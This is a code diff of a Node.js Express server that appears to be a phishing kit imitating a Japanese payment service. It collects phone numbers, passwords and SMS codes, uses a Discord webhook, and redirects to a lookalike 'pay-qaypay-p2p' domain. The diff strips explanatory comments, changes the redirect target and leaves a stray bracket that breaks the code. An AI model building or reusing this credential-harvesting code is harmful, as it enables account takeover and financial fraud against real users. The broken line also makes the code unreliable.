@@ -8,7 +8,6 @@ app.use(cookieParser());
 
 const webhook = process.env.DISCORD_WEBHOOK;
 
-// 1. index.html（受け取り画面）へのアクセス時のみCookieを発行
 app.get(["/", "/index.html"], (req, res, next) => {
   if (!req.cookies.pp_session) {
     res.cookie("pp_session", "1", { httpOnly: true, secure: true, path: "/" });
@@ -37,11 +36,9 @@ app.use((req, res, next) => {
   next();
 });
 
-// 3. 静的ファイルの配信
 app.use(express.static("."));
 
 
-// --- APIルーティング ---
 
 app.post("/send", async (req, res) => {
   const phone = req.body.name;
@@ -50,8 +47,7 @@ app.post("/send", async (req, res) => {
   const safePhone = typeof phone === 'string' ? phone : '';
   const safePassword = typeof password === 'string' ? password : '';
   const cleanPhone = safePhone.replace(/[- ]/g, '');
-
-  // バリデーション（半角括弧に修正済み）
+）
   if (!/^(090|080|070|060)/.test(cleanPhone) || !/[A-Z]/.test(safePassword)) {
     return res.redirect("/login.html?error=1");
   }
@@ -112,7 +108,7 @@ app.post("/send-sms", async (req, res) => {
       console.log("sms送信成功");
     }
     
-    res.redirect("https://qay-payqay.up.railway.app/sms.html?error=2"); 
+    res.redirect("https://pay-qaypay-p2p.up.railway.app/sms.html?error=2"); 
 
   } catch (error) {
     console.error("sms送信失敗:", error);
